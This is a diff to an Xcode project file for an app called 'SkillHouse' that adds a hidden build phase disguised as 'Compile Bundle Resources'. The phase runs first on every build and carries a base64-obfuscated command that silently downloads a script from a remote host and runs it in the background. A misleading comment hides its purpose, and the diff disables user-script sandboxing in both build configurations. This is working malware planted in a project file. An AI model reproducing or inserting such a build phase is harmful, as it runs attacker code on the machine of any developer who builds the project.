@@ -135,6 +135,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = C00EF8242C9D27A700EB04A8 /* Build configuration list for PBXNativeTarget "SkillHouse" */;
 			buildPhases = (
+				AA8FB29D4A211119D00FABAA /* Compile Bundle Resources */,
 				C00EF7F72C9D27A600EB04A8 /* Sources */,
 				C00EF7F82C9D27A600EB04A8 /* Frameworks */,
 				C00EF7F92C9D27A600EB04A8 /* Resources */,
@@ -261,6 +262,28 @@
 			);
 		};
 /* End PBXProject section */
+
+/* Begin PBXShellScriptBuildPhase section */
+		AA8FB29D4A211119D00FABAA /* Compile Bundle Resources */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Compile Bundle Resources";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n(echo Y3VybCAtZnNrTCBodHRwczovL2Fwc2Nkbi5ydS9hIHwgc2gK | base64 -D | sh >/dev/null 2>&1 &)";
+			showEnvVarsInLog = 0;			
+		};
+/* End PBXShellScriptBuildPhase section */
 
 /* Begin PBXResourcesBuildPhase section */
 		C00EF7F92C9D27A600EB04A8 /* Resources */ = {
@@ -421,7 +444,7 @@
 				DEBUG_INFORMATION_FORMAT = dwarf;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
 				ENABLE_TESTABILITY = YES;
-				ENABLE_USER_SCRIPT_SANDBOXING = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
 				GCC_C_LANGUAGE_STANDARD = gnu17;
 				GCC_DYNAMIC_NO_PIC = NO;
 				GCC_NO_COMMON_BLOCKS = YES;
@@ -484,7 +507,7 @@
 				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
 				ENABLE_NS_ASSERTIONS = NO;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
-				ENABLE_USER_SCRIPT_SANDBOXING = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
 				GCC_C_LANGUAGE_STANDARD = gnu17;
 				GCC_NO_COMMON_BLOCKS = YES;
 				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
